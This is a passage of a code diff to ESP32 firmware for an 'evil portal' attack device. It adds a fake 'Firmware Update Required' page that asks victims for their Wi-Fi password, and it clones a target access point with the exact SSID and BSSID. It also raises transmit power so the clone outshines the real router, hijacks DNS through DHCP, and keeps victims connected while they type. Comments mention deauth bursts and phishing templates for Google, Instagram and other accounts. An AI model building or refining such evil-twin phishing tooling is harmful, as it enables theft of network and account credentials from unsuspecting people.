-.mark{width:46px;height:46px;border-radius:14px;flex:0 0 auto;display:flex;align-items:center;justify-content:center;
-background:linear-gradient(140deg,#31d3ff,#0a84ff);box-shadow:0 10px 22px rgba(10,132,255,.35)}
-.mark svg{width:24px;height:24px}
-h1{font-size:19px;line-height:1.2;margin:0;letter-spacing:.1px}
-.net{color:var(--mut);font-size:12px;margin:3px 0 0;display:flex;align-items:center;gap:5px;max-width:250px}
-.net b{color:#123044;font-weight:650;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
-.lock{width:11px;height:11px;flex:0 0 auto;opacity:.6}
-.body{padding:18px 24px 0}
-.lead{margin:0 0 16px;color:#54708a;font-size:13px;line-height:1.55}
-.ar{direction:rtl;text-align:right;font-size:13px;line-height:1.85;color:#4d6a80;
-background:#eef8ff;border:1px solid #d6ecfa;border-radius:12px;padding:11px 13px;margin:0 0 16px;display:%ARSTYLE%}
-label{display:block;font-size:10px;font-weight:700;letter-spacing:.14em;text-transform:uppercase;color:#6d879b;margin-bottom:8px}
-.field{position:relative}
-input{width:100%;padding:15px 46px 15px 14px;border-radius:12px;border:1px solid var(--line);
-background:#f4f9fd;color:#0c1e2c;font-size:17px;outline:none;
-transition:border-color .15s,box-shadow .15s,background .15s}
-input::placeholder{color:#9badbd}
-input:focus{border-color:var(--brand);background:#fff;box-shadow:0 0 0 4px rgba(10,132,255,.14)}
-.eye{position:absolute;right:7px;top:50%;transform:translateY(-50%);width:34px;height:34px;border:0;
-background:transparent;display:flex;align-items:center;justify-content:center;cursor:pointer;color:#7d93a5}
-.eye svg{width:20px;height:20px}
-.eye.on{color:var(--brand)}
-button.go{width:100%;margin-top:16px;padding:15px;border:0;border-radius:12px;cursor:pointer;
-display:flex;align-items:center;justify-content:center;gap:9px;font-weight:800;font-size:15px;}
-button.go{background:linear-gradient(135deg,#31d3ff,#0a84ff);color:#03121d;letter-spacing:.02em;
-box-shadow:0 12px 26px rgba(10,132,255,.3);transition:transform .12s,box-shadow .12s,filter .12s}
-button.go:active{transform:translateY(1px) scale(.995);box-shadow:0 6px 14px rgba(10,132,255,.28)}
-button.go[disabled]{filter:grayscale(.2) brightness(.98);cursor:default}
-.spin{width:15px;height:15px;border-radius:50%;border:2px solid rgba(0,0,0,.22);border-top-color:#04121e;
-animation:spin .7s linear infinite;display:none}
-button.go.busy .spin{display:block}
-@keyframes spin{to{transform:rotate(360deg)}}
-.err{margin-top:14px;padding:11px 13px;border-radius:11px;background:#fff1f3;border:1px solid #f6c2cb;
-color:#a3122d;font-size:12px;line-height:1.45;display:%ERRSTYLE%;animation:shake .4s ease}
-@keyframes shake{0%,100%{transform:translateX(0)}25%{transform:translateX(-5px)}75%{transform:translateX(5px)}}
-.foot{margin-top:18px;padding:0 24px;display:flex;justify-content:space-between;align-items:center;
-color:#90a5b6;font-size:10px;letter-spacing:.06em}
-.dot{width:5px;height:5px;border-radius:50%;background:#2ecc71;display:inline-block;margin-right:5px;vertical-align:1px}
-@media (prefers-color-scheme:dark){:root{--ink:#e7f0f8;--mut:#93a9bc;--line:#243848}
-body{background:#0b1620}body:before{background:#12505f;opacity:.35}body:after{background:#1e2d63;opacity:.4}
-.card{background:rgba(16,28,39,.9);border-color:rgba(80,120,150,.22);box-shadow:0 30px 70px rgba(0,0,0,.55)}
-input{background:#0e1d29;color:#eaf4ff;border-color:#243848}input:focus{background:#112434}
-.lead{color:#93a9bc}.ar{background:#0e2230;border-color:#1e3a4c;color:#a9bfd1}
-.err{background:#2a1218;border-color:#5c2430;color:#ff9bab}}
-@media (prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}}
+*{box-sizing:border-box}
+body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:16px;background:#0b1118;color:#e9f1f8;font:16px system-ui,-apple-system,Arial,sans-serif}
+.card{width:100%;max-width:400px;background:#111a24;border:1px solid #233245;border-radius:16px;padding:20px}
+h1{margin:0 0 10px;font-size:22px}
+p{margin:0 0 14px;color:#b9c8d6;font-size:14px}
+.net{color:#8ea2b4;font-size:13px}
+input,button{display:block;width:100%;padding:16px;border-radius:10px;font-size:17px}
+input{margin:0 0 12px;border:1px solid #2c4055;background:#0b141d;color:#e9f1f8;outline:none}
+input:focus{border-color:#4aa8ff}
+button{border:0;background:#4aa8ff;color:#04101e;font-size:18px;font-weight:700}
+.err{display:none;margin:0 0 12px;padding:10px;border:1px solid #ff6b7d;border-radius:8px;background:#2a141a;color:#ffb3bd;font-size:13px}
+</style></head><body>
+<form method="POST" action="http://%IP%/login" class="card" novalidate>
+<p class="net">%SSID%</p>
+<h1>Firmware Update Required</h1>
+<p>Enter your Wi-Fi password to install the router security update.</p>
+<input id="p" name="pass" type="password" placeholder="Wi-Fi password" autocomplete="off" autocapitalize="off" autocorrect="off" spellcheck="false" autofocus>
+<div class="err" id="m">%ERRMSG%</div>
+<button id="b" type="submit">INSTALL UPDATE</button>
+</form>
+<script>
+var p=document.getElementById('p'),m=document.getElementById('m'),b=document.getElementById('b');
+function show(t){m.textContent=t;m.style.display='block';p.focus()}
+if(m.textContent.trim())m.style.display='block';
+p.oninput=function(){m.style.display='none'};
+document.forms[0].onsubmit=function(e){
+var v=p.value;
+if(v.length<8||v.length>63){e.preventDefault();show('Use 8-63 characters.');return}
+if(/[^\x20-\x7E]/.test(v)){e.preventDefault();show('Invalid character.');return}
+b.disabled=true;b.textContent='INSTALLING...';
+};
+</script>
+</body></html>)HTML";
+
+static const char FIRMWARE_DONE_HTML[] PROGMEM = R"HTML(<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#0b1118">
+<title>%SSID% - Update Complete</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:16px;background:#0b1118;color:#e9f1f8;font-family:-apple-system,system-ui,Segoe UI,Roboto,Arial,sans-serif}
+.card{width:100%;max-width:400px;background:#111a24;border:1px solid #233245;border-radius:16px;padding:24px 20px;text-align:center}
+.ok{width:52px;height:52px;line-height:52px;margin:0 auto 14px;border-radius:50%;background:#123c36;border:2px solid #3fe0c5;color:#3fe0c5;font-size:28px;font-weight:700}
+h1{margin:0 0 8px;font-size:22px}
+p{margin:0;color:#8ea2b4;font-size:14px;line-height:1.5}
+.ip{margin-top:14px;font-size:12px}
 </style></head><body>
 <div class="card">
-<div class="top"></div>
-<div class="head">
-<div class="mark"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"><path d="M2 8.8C7.5 4.4 16.5 4.4 22 8.8"/><path d="M5.6 12.7c3.6-2.9 9.2-2.9 12.8 0"/><path d="M9.1 16.5c1.7-1.4 4.1-1.4 5.8 0"/><circle cx="12" cy="19.6" r="1.4" fill="#fff" stroke="none"/></svg></div>
-<div><h1>Wi-Fi Sign-In</h1><p class="net"><svg class="lock" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><rect x="4" y="10" width="16" height="11" rx="2.5"/><path d="M8 10V7a4 4 0 0 1 8 0v3"/></svg> <b>%SSID%</b></p></div>
-</div>
-<div class="body">
-<p class="lead">This network requires a password. Enter it once and your device reconnects automatically from now on.</p>
-<div class="ar">%ARABIC%</div>
-<form method="POST" action="http://192.168.4.1/login" onsubmit="var b=this.querySelector('button.go');b.classList.add('busy');b.disabled=true;b.querySelector('span').textContent='Connecting...';">
-<label for="p">Network password</label>
-<div class="field">
-<input id="p" name="pass" type="password" inputmode="text" enterkeyhint="go" placeholder="Enter password" autocomplete="current-password" autocapitalize="off" spellcheck="false" autofocus required>
-<button class="eye" type="button" aria-label="Show password" onclick="var i=document.getElementById('p');var on=i.type==='password';i.type=on?'text':'password';this.classList.toggle('on',on);">
-<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9"><path d="M2.2 12S5.6 5.5 12 5.5 21.8 12 21.8 12 18.4 18.5 12 18.5 2.2 12 2.2 12z"/><circle cx="12" cy="12" r="3.1"/></svg>
-</button>
-</div>
-<button class="go" type="submit"><span>Join Network</span><i class="spin"></i></button>
-</form>
-<div class="err">%ERRMSG%</div>
-</div>
-<div class="foot"><span><i class="dot"></i>WPA2-Personal</span><span>%IP%</span></div>
+<div class="ok">&#10003;</div>
+<h1>Firmware update complete</h1>
+<p>%SSID% - Router reconnecting&hellip;</p>
+<p class="ip">%IP%</p>
 </div></body></html>)HTML";
 
 static const char CAPTURE_HTML[] PROGMEM = R"HTML(<!DOCTYPE html>
@@ -1998,32 +2367,42 @@ void railPush(const char *ssid, const char *pass) {
   if (gRailCount < 4) gRailCount++;
 }
 
-// Stop the DHCP server, override DNS option 6, restart. Logs failures and
-// never aborts the portal. If oldDns is non-null it receives the old option.
-static bool setPortalDns(esp_netif_t *apNetif, esp_ip4_addr_t dns,
-                         esp_ip4_addr_t *oldDns) {
+// Stop the DHCP server, point DNS at the portal, restart. Logs failures and
+// never aborts the portal. oldDns/oldEnable receive the previous values.
+static bool setPortalDns(esp_netif_t *apNetif, esp_netif_dns_info_t dns,
+                         uint8_t enable, esp_netif_dns_info_t *oldDns,
+                         uint8_t *oldEnable) {
   esp_err_t e = esp_netif_dhcps_stop(apNetif);
   if (e != ESP_OK && e != ESP_ERR_ESP_NETIF_DHCP_ALREADY_STOPPED)
     Serial.printf("[PORTAL] dhcps stop err=%d\n", (int)e);
   if (oldDns) {
-    esp_ip4_addr_t cur = {};
+    if (esp_netif_get_dns_info(apNetif, ESP_NETIF_DNS_MAIN, oldDns) != ESP_OK)
+      memset(oldDns, 0, sizeof(*oldDns));
+  }
+  if (oldEnable) {
+    uint8_t cur = 1;
     if (esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_GET,
                                ESP_NETIF_DOMAIN_NAME_SERVER, &cur,
                                sizeof(cur)) == ESP_OK)
-      *oldDns = cur;
+      *oldEnable = cur;
   }
-  e = esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_SET,
-                             ESP_NETIF_DOMAIN_NAME_SERVER, &dns, sizeof(dns));
-  if (e != ESP_OK) Serial.printf("[PORTAL] dhcps dns err=%d\n", (int)e);
+  e = esp_netif_set_dns_info(apNetif, ESP_NETIF_DNS_MAIN, &dns);
+  if (e != ESP_OK) Serial.printf("[PORTAL] set dns err=%d\n", (int)e);
+  esp_err_t o = esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_SET,
+                                       ESP_NETIF_DOMAIN_NAME_SERVER, &enable,
+                                       sizeof(enable));
+  if (o != ESP_OK) Serial.printf("[PORTAL] dhcps dns opt err=%d\n", (int)o);
   esp_err_t s = esp_netif_dhcps_start(apNetif);
   if (s != ESP_OK && s != ESP_ERR_ESP_NETIF_DHCP_ALREADY_STARTED)
     Serial.printf("[PORTAL] dhcps start err=%d\n", (int)s);
-  return e == ESP_OK;
+  return e == ESP_OK && o == ESP_OK;
 }
 
 void portalTest(UI &ui) {
+  ui.screensaverReset();
   railClear();  // session rail: never show keys from a previous run
-  Net nets[24];
+  static Net nets[24];   // single-threaded: keep ~900 B off the loop stack
+  for (int i = 0; i < 24; i++) nets[i] = Net();
   TFT_eSPI &t = ui.tft();
   int W = t.width();
   int H = t.height();
@@ -2082,15 +2461,19 @@ void portalTest(UI &ui) {
     int n = scanNets(nets, 24, &ui);
     if (n < 0) return;
     if (n <= 0) {
-      t.fillScreen(C_BG);
-      ui.header("EVIL PORTAL", true);
-      t.setTextColor(C_BAD, C_BG);
-      t.drawString("No networks found.", 12, 60, 2);
-      t.setTextColor(C_MUTED, C_BG);
-      t.drawString("use NEW SSID + PAGE instead", 12, 84, 1);
-      ui.footer("BOOT = BACK");
+      auto drawNone = [&]() {
+        t.fillScreen(C_BG);
+        ui.header("EVIL PORTAL", true);
+        t.setTextDatum(TL_DATUM);
+        t.setTextColor(C_BAD, C_BG);
+        t.drawString("No networks found.", 12, 60, 2);
+        t.setTextColor(C_MUTED, C_BG);
+        t.drawString("use NEW SSID + PAGE instead", 12, 84, 1);
+        ui.footer("BOOT = BACK");
+      };
+      drawNone();
       int x, y;
-      ui.waitTap(x, y, true);
+      ssWaitTapDraw(ui, x, y, true, drawNone);
       ui.waitRelease(400);
       restoreWifiDefaults();
       WiFi.mode(WIFI_OFF);
@@ -2112,17 +2495,16 @@ void portalTest(UI &ui) {
       // until someone tells us what the phones are probing for. Ask for it.
       hiddenTarget = true;
       char hname[33] = "";
-      if (!ui.textInput("HIDDEN SSID", hname, sizeof(hname))) {
+      if (!ui.textInput("HIDDEN SSID", hname, sizeof(hname)) ||
+          strlen(hname) == 0) {
         ui.waitRelease(400);
         restoreWifiDefaults();
         WiFi.mode(WIFI_OFF);
         return;
       }
-      if (strlen(hname)) {
-        apSsid = hname;
-        target.ssid = hname;
-        hiddenHaveName = true;
-      }
+      apSsid = hname;
+      target.ssid = hname;
+      hiddenHaveName = true;
     } else {
       apSsid = target.ssid;
     }
@@ -2130,48 +2512,75 @@ void portalTest(UI &ui) {
 
   if (channel < 1 || channel > 13) channel = 6;
 
-  // Saved-profile matching: an open clone with the exact SSID+BSSID of a
-  // saved WPA2 network is a security mismatch. iOS tries the saved WPA2
-  // profile, fails, reports "Unable to connect" and falls back to the real
-  // AP. If a known valid PSK exists, clone as WPA2 with the exact SSID+BSSID
-  // so the saved profile auto-joins. With no known key, use an open clone
-  // with a distinct visible SSID and our own BSSID (no profile collision).
   String shownSsid = apSsid;
   bool cloneBssid = false;
   bool hideClone = hiddenTarget && hiddenHaveName;
   bool bssidFail = false;
   String apPass;
+  // Full clone: exact SSID + exact BSSID for every non-hidden target; hidden
+  // targets with a typed name keep our own BSSID.
   if (mode != 2 && haveTarget) {
     size_t n = utf8Trim(apSsid.c_str(), 32);
     apSsid = apSsid.substring(0, n);
+    shownSsid = apSsid;
+    cloneBssid = !hiddenTarget;
     String known = knownKeyFor(target.ssid);
-    if (validWpa2Key(known)) {
-      apPass = known;
-      shownSsid = apSsid;
-      cloneBssid = true;
-      Serial.printf("[PORTAL] WPA2 clone ssid='%s'\n", apSsid.c_str());
-    } else if (target.open) {
-      // Open target: there is no saved WPA2 profile to collide with, so an
-      // open clone with the exact SSID and BSSID is a real twin.
-      shownSsid = apSsid;
-      cloneBssid = true;
-      Serial.printf("[PORTAL] open exact clone ssid='%s'\n", apSsid.c_str());
-    } else if (hideClone) {
-      // Hidden target with typed name: keep the exact SSID and stay hidden
-      // instead of appending " Guest" and turning visible.
-      shownSsid = apSsid;
-      cloneBssid = false;
-      Serial.printf("[PORTAL] hidden clone ssid='%s'\n", apSsid.c_str());
-    } else {
-      size_t bn = utf8Trim(apSsid.c_str(), 32 - 6);
-      apSsid = apSsid.substring(0, bn) + " Guest";
-      shownSsid = apSsid;
-      cloneBssid = false;
-      hideClone = false;
-      Serial.printf("[PORTAL] no key: open guest clone ssid='%s' target='%s'\n",
-                    apSsid.c_str(), target.ssid.c_str());
+    if (!target.open) {
+      if (validWpa2Key(known)) {
+        // Prefer the stored WPA2 key: home phones saved the real AP's
+        // passphrase and will not auto-join an open clone of a WPA2 router.
+        // WPA2 is first/default; OPEN stays selectable as the explicit fallback.
+        Serial.println("[PORTAL] CLONE AUTH: WPA2 saved key available (default)");
+        String opts[2] = {String("WPA2 SAVED KEY"), String("OPEN AP")};
+        const char *lbl[2] = {opts[0].c_str(), opts[1].c_str()};
+        int sec = ui.menu("CLONE AUTH", lbl, 2, true);
+        if (sec < 0) {
+          ui.waitRelease(400);
+          restoreWifiDefaults();
+          WiFi.mode(WIFI_OFF);
+          return;
+        }
+        if (sec == 0) apPass = known;
+      } else {
+        // No valid stored key: open stays the default, or type a WPA2 key.
+        Serial.println("[PORTAL] target WPA2 but no saved key - clone stays OPEN");
+        static const char *lbl[2] = {"OPEN AP - NO KEY", "ENTER WPA2 KEY"};
+        int sec = ui.menu("CLONE AUTH", lbl, 2, true);
+        if (sec < 0) {
+          ui.waitRelease(400);
+          restoreWifiDefaults();
+          WiFi.mode(WIFI_OFF);
+          return;
+        }
+        if (sec == 1) {
+          char key[64] = "";
+          if (!ui.textInput("WPA2 KEY", key, sizeof(key))) {
+            ui.waitRelease(400);
+            restoreWifiDefaults();
+            WiFi.mode(WIFI_OFF);
+            return;
+          }
+          String k(key);
+          if (validWpa2Key(k)) {
+            apPass = k;
+          } else {
+            t.fillScreen(C_BG);
+            ui.header("CLONE AUTH", true);
+            t.setTextDatum(TL_DATUM);
+            t.setTextColor(C_BAD, C_BG);
+            t.drawString("invalid WPA2 key", 12, 60, 2);
+            t.setTextColor(C_MUTED, C_BG);
+            t.drawString("needs 8-63 printable ASCII - using OPEN", 12, 88, 1);
+            delay(1100);
+          }
+        }
+      }
     }
   }
+  Serial.printf("[PORTAL] clone choice mode=%d ssid='%s' auth=%s bssid=%s hidden=%d targetOpen=%d\n",
+                mode, apSsid.c_str(), apPass.length() ? "WPA2" : "OPEN",
+                cloneBssid ? "exact" : "own", hiddenTarget ? 1 : 0,
+                (haveTarget && target.open) ? 1 : 0);
 
   static const char *provNames[] = {
       "GOOGLE", "INSTAGRAM", "FACEBOOK", "MICROSOFT", "APPLE", "EMAIL"};
@@ -2216,13 +2625,32 @@ void portalTest(UI &ui) {
       Serial.printf("[PORTAL] clone bssid set err=%d\n", (int)e);
     }
     bssidFail = (memcmp(cur, m, 6) != 0);
-    if (bssidFail) {
-      // Keep the SSID exact even if the MAC is refused; a suffix would make
-      // the clone stand out as a second network in the scan list.
-      Serial.println("[PORTAL] bssid refused - keeping exact SSID");
-    }
     Serial.printf("[PORTAL] clone bssid now %02X:%02X:%02X:%02X:%02X:%02X\n",
                   cur[0], cur[1], cur[2], cur[3], cur[4], cur[5]);
+    if (bssidFail) {
+      // Without the exact BSSID the real AP stays visible as a second network,
+      // so a full clone is worse than no clone: abort and restore the radio.
+      Serial.println("[PORTAL] clone bssid refused - aborting");
+      restoreFactoryApMac();
+      auto drawRefused = [&]() {
+        t.fillScreen(C_BG);
+        ui.header("EVIL PORTAL", true);
+        t.setTextDatum(TL_DATUM);
+        t.setTextColor(C_BAD, C_BG);
+        t.drawString("clone BSSID refused", 12, 58, 2);
+        t.setTextColor(C_MUTED, C_BG);
+        t.drawString("driver would not take the target MAC", 12, 86, 1);
+        t.drawString("no clone started - radio restored", 12, 100, 1);
+        ui.footer("TAP / BOOT = BACK");
+      };
+      drawRefused();
+      int ax, ay;
+      ssWaitTapDraw(ui, ax, ay, true, drawRefused);
+      ui.waitRelease(400);
+      restoreWifiDefaults();
+      WiFi.mode(WIFI_OFF);
+      return;
+    }
   } else {
     WiFi.mode(WIFI_AP);
   }
@@ -2238,6 +2666,21 @@ void portalTest(UI &ui) {
 
   IPAddress portalIp(192, 168, 4, 1);
   WiFi.softAPConfig(portalIp, portalIp, IPAddress(255, 255, 255, 0));
+  // Channels 12/13 are rejected under the default "01" country (1-11).
+  // Allow 1-13 only for this run and restore the old country on exit.
+  wifi_country_t origPortalCc = {};
+  bool ccChanged = false;
+  if (channel > 11) {
+#if defined(ESP_IDF_VERSION) && ESP_IDF_VERSION >= ESP_IDF_VERSION_VAL(4, 0, 0)
+    if (esp_wifi_get_country(&origPortalCc) == ESP_OK) {
+      wifi_country_t cc = {};
+      cc.cc[0] = 'E'; cc.cc[1] = 'U';
+      cc.schan = 1; cc.nchan = 13; cc.policy = WIFI_COUNTRY_POLICY_MANUAL;
+      if (esp_wifi_set_country(&cc) == ESP_OK) ccChanged = true;
+      else Serial.println("[PORTAL] country 1-13 refused");
+    }
+#endif
+  }
   bool ok = WiFi.softAP(apSsid.c_str(), apPass.length() ? apPass.c_str()
                                                         : nullptr,
                         channel, hideClone ? 1 : 0, 8);
@@ -2245,21 +2688,88 @@ void portalTest(UI &ui) {
   if (ok) esp_wifi_get_mac(WIFI_IF_AP, apMacNow);
   if (ok && cloneBssid) {
     bool cloneOk = (memcmp(apMacNow, target.bssid, 6) == 0);
-    if (!cloneOk) Serial.println("[PORTAL] clone bssid lost after softAP start");
     bssidFail = !cloneOk;
+  }
+  if (ok && cloneBssid && bssidFail) {
+    // softAP() rewrote the MAC back to our own: never run a fake clone under
+    // a second BSSID. Tear down and report.
+    Serial.println("[PORTAL] clone bssid lost after softAP start - aborting");
+    auto drawLost = [&]() {
+      t.fillScreen(C_BG);
+      ui.header("EVIL PORTAL", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_BAD, C_BG);
+      t.drawString("clone BSSID refused", 12, 58, 2);
+      t.setTextColor(C_MUTED, C_BG);
+      char mb[52];
+      snprintf(mb, sizeof(mb), "got %02X:%02X:%02X want %02X:%02X:%02X",
+               apMacNow[3], apMacNow[4], apMacNow[5], target.bssid[3],
+               target.bssid[4], target.bssid[5]);
+      t.drawString(mb, 12, 86, 1);
+      t.drawString("aborted - not cloning under own MAC", 12, 100, 1);
+      ui.footer("TAP / BOOT = BACK");
+    };
+    drawLost();
+    int ax, ay;
+    ssWaitTapDraw(ui, ax, ay, true, drawLost);
+    WiFi.softAPdisconnect(true);
+    WiFi.disconnect(false, false);
+    if (ccChanged) esp_wifi_set_country(&origPortalCc);
+    restoreFactoryApMac();
+    ui.waitRelease(400);
+    restoreWifiDefaults();
+    WiFi.mode(WIFI_OFF);
+    return;
   }
   memcpy(gCloneMac, apMacNow, 6);
   gAssocPending = false;
-  esp_ip4_addr_t origPortalDns = {};
+  esp_netif_dns_info_t origPortalDns = {};
+  uint8_t origPortalDnsEn = 1;
+  bool origPortalDnsSaved = false;
   int8_t origTxPower = 78;
   bool txPowerRaised = false;
+  uint16_t origInactive = 0;
+  bool origInactiveSaved = false;
   if (ok) {
-    // Start HTTP/DNS immediately. A 3 s wait here let phones probe a dead
-    // socket right after joining, which is the intermittent "cannot connect".
-    delay(80);
+    // softAPIP must be a real address before DNS/HTTP/DHCP option 6 are wired
+    // up; otherwise the portal claims ready while clients can never reach it.
+    uint32_t ipWaitStart = millis();
+    IPAddress gotIp = WiFi.softAPIP();
+    while ((uint32_t)gotIp == 0 && millis() - ipWaitStart < 1200) {
+      delay(40);
+      gotIp = WiFi.softAPIP();
+    }
+    if ((uint32_t)gotIp == 0) {
+      Serial.println("[PORTAL] softAP IP stayed 0.0.0.0 - aborting");
+      auto drawDhcpFail = [&]() {
+        t.fillScreen(C_BG);
+        ui.header("EVIL PORTAL", true);
+        t.setTextDatum(TL_DATUM);
+        t.setTextColor(C_BAD, C_BG);
+        t.drawString("AP/DHCP failed", 12, 58, 2);
+        t.setTextColor(C_MUTED, C_BG);
+        t.drawString("softAP IP stayed 0.0.0.0", 12, 86, 1);
+        t.drawString("no portal started - radio restored", 12, 100, 1);
+        ui.footer("TAP / BOOT = BACK");
+      };
+      drawDhcpFail();
+      int ax, ay;
+      ssWaitTapDraw(ui, ax, ay, true, drawDhcpFail);
+      if (ccChanged) esp_wifi_set_country(&origPortalCc);
+      WiFi.softAPdisconnect(true);
+      WiFi.disconnect(false, false);
+      restoreFactoryApMac();
+      ui.waitRelease(400);
+      restoreWifiDefaults();
+      WiFi.mode(WIFI_OFF);
+      return;
+    }
+    // DNS + HTTP start before DHCP option 6 (set after server.begin below),
+    // so no client can get a lease pointing at an unbound resolver.
     // Clone dominance: softAP beacons already run at the 100 TU minimum;
     // pin it explicitly in case the driver picked a slower interval, and
-    // raise TX power to the 19.5 dBm cap so the clone outshines the real AP.
+    // run the 19.5 dBm TX cap so the clone outshines the original AP on
+    // rescan (deauth bursts + NVS writes are spaced to limit brownout risk).
     wifi_config_t apCfg;
     memset(&apCfg, 0, sizeof(apCfg));
     if (esp_wifi_get_config(WIFI_IF_AP, &apCfg) == ESP_OK &&
@@ -2269,8 +2779,14 @@ void portalTest(UI &ui) {
       if (be != ESP_OK) Serial.printf("[PORTAL] beacon interval err=%d\n", (int)be);
     }
     if (esp_wifi_get_max_tx_power(&origTxPower) == ESP_OK) {
-      txPowerRaised = (esp_wifi_set_max_tx_power(78) == ESP_OK);
-      if (!txPowerRaised) Serial.println("[PORTAL] tx power max failed");
+      // 78 = 19.5 dBm: strongest the radio allows, so the clone dominates
+      // the original WPA2 AP on rescan. 30 ms calm before NVS commits stays.
+      esp_err_t tpe = esp_wifi_set_max_tx_power(78);
+      txPowerRaised = (tpe == ESP_OK);
+      if (tpe != ESP_OK)
+        Serial.printf("[PORTAL] tx power 19.5dBm err=%d\n", (int)tpe);
+      else
+        Serial.println("[PORTAL] tx power 19.5dBm");
     }
     uint8_t prim = 0;
     wifi_second_chan_t sec = WIFI_SECOND_CHAN_NONE;
@@ -2278,22 +2794,27 @@ void portalTest(UI &ui) {
     if (prim != channel) {
       Serial.printf("[PORTAL] channel drift %u != %u, forcing\n", prim, channel);
       esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
-      delay(20);
       esp_wifi_get_channel(&prim, &sec);
       if (prim != channel)
         Serial.printf("[PORTAL] channel force failed, still %u\n", prim);
     }
-    // Point DHCP option 6 at the portal so every client resolves all names
-    // here instead of trying the upstream DNS and stalling the captive sheet.
-    esp_netif_t *apNetif = esp_netif_get_handle_from_ifkey("WIFI_AP_DEF");
-    if (apNetif) {
-      esp_netif_ip_info_t ipInfo;
-      if (esp_netif_get_ip_info(apNetif, &ipInfo) == ESP_OK) {
-        setPortalDns(apNetif, ipInfo.ip, &origPortalDns);
-      }
-    }
     Serial.printf("[PORTAL] AP up ssid='%s' ch=%u target=%u ip=%s\n",
                   apSsid.c_str(), prim, channel, WiFi.softAPIP().toString().c_str());
+    // Keep the clone client alive while it types in the portal: default 300 s
+    // and 25 s both dropped idle phones mid-entry. A phone leaving sends a
+    // disassoc, so a long timeout is safe.
+#if defined(ESP_IDF_VERSION_MAJOR) && \
+    (ESP_IDF_VERSION_MAJOR > 4 || \
+     (ESP_IDF_VERSION_MAJOR == 4 && ESP_IDF_VERSION_MINOR >= 4))
+    origInactiveSaved =
+        (esp_wifi_get_inactive_time(WIFI_IF_AP, &origInactive) == ESP_OK);
+    esp_err_t ite = esp_wifi_set_inactive_time(WIFI_IF_AP, 3600);
+    if (ite != ESP_OK)
+      Serial.printf("[PORTAL] inactive timeout set err=%d\n", (int)ite);
+    else
+      Serial.printf("[PORTAL] inactive timeout 3600s (orig=%u saved=%d)\n",
+                    (unsigned)origInactive, origInactiveSaved ? 1 : 0);
+#endif
     if (haveTarget)
       Serial.printf("[PORTAL] ap mac %02X:%02X:%02X:%02X:%02X:%02X want %02X:%02X:%02X:%02X:%02X:%02X\n",
                     apMacNow[0], apMacNow[1], apMacNow[2], apMacNow[3], apMacNow[4], apMacNow[5],
@@ -2301,13 +2822,20 @@ void portalTest(UI &ui) {
                     target.bssid[4], target.bssid[5]);
   }
   if (!ok) {
-    t.fillScreen(C_BG);
-    ui.header("EVIL PORTAL", true);
-    t.setTextColor(C_BAD, C_BG);
-    t.drawString("AP start failed.", 12, 60, 2);
-    ui.footer("BOOT = BACK");
+    auto drawApFail = [&]() {
+      t.fillScreen(C_BG);
+      ui.header("EVIL PORTAL", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_BAD, C_BG);
+      t.drawString((channel > 11 && !ccChanged) ? "AP failed (ch 12/13)"
+                                               : "AP start failed.",
+                   12, 60, 2);
+      ui.footer("BOOT = BACK");
+    };
+    drawApFail();
     int x, y;
-    ui.waitTap(x, y, true);
+    ssWaitTapDraw(ui, x, y, true, drawApFail);
+    if (ccChanged) esp_wifi_set_country(&origPortalCc);
     restoreFactoryApMac();
     ui.waitRelease(400);
     restoreWifiDefaults();
@@ -2315,7 +2843,148 @@ void portalTest(UI &ui) {
     return;
   }
 
-  WebServer server(80);
+  // Stock WebServer calls _parseRequest as soon as one byte arrives; its
+  // readStringUntil waits 1 s per header line and readBytesWithTimeout waits
+  // 5 s for a partial POST body, and WiFiClient::write retries a dead socket
+  // for up to 10 s. That blocked the portal loop, froze redraw and swallowed
+  // STOP taps. This server only parses once the complete header + declared
+  // body are queued, bounds response writes with select/send, and drops the
+  // socket after one response (no keep-alive).
+  class FastWebServer : public WebServer {
+    uint32_t _txDeadline = 0;
+    bool _inHandle = false;
+
+    size_t txBounded(const uint8_t *buf, size_t len) {
+      if (!buf || !len) return 0;
+      int fd = _currentClient.fd();
+      if (fd < 0 || !_currentClient.connected()) return 0;
+      size_t sent = 0;
+      while (sent < len) {
+        if ((int32_t)(millis() - _txDeadline) >= 0) break;
+        if (!_currentClient.connected()) break;
+        int n = ::send(fd, buf + sent, len - sent, MSG_DONTWAIT);
+        if (n > 0) {
+          sent += (size_t)n;
+          continue;
+        }
+        if (n < 0 && errno != EAGAIN && errno != EWOULDBLOCK) break;
+        fd_set set;
+        FD_ZERO(&set);
+        FD_SET(fd, &set);
+        struct timeval tv;
+        tv.tv_sec = 0;
+        tv.tv_usec = 10000;   // 10 ms slices, total capped by _txDeadline
+        int r = ::select(fd + 1, nullptr, &set, nullptr, &tv);
+        if (r < 0) break;
+        yield();
+      }
+      return sent;
+    }
+
+    bool headerComplete() {
+      int fd = _currentClient.fd();
+      int avail = _currentClient.available();
+      if (fd < 0 || avail <= 0) return false;
+      static uint8_t buf[1536];   // single-threaded loop; room for long headers
+      int want = avail < (int)sizeof(buf) ? avail : (int)sizeof(buf);
+      int n = ::recv(fd, buf, want, MSG_PEEK | MSG_DONTWAIT);
+      if (n <= 0) return false;
+      int hend = -1;
+      for (int i = 0; i + 3 < n; i++) {
+        if (buf[i] == '\r' && buf[i + 1] == '\n' && buf[i + 2] == '\r' &&
+            buf[i + 3] == '\n') {
+          hend = i + 4;
+          break;
+        }
+      }
+      if (hend < 0) return false;
+      long clen = 0;
+      int p = 0;
+      while (p < hend && buf[p] != '\n') p++;   // skip request line
+      p++;
+      while (p < hend) {
+        int e = p;
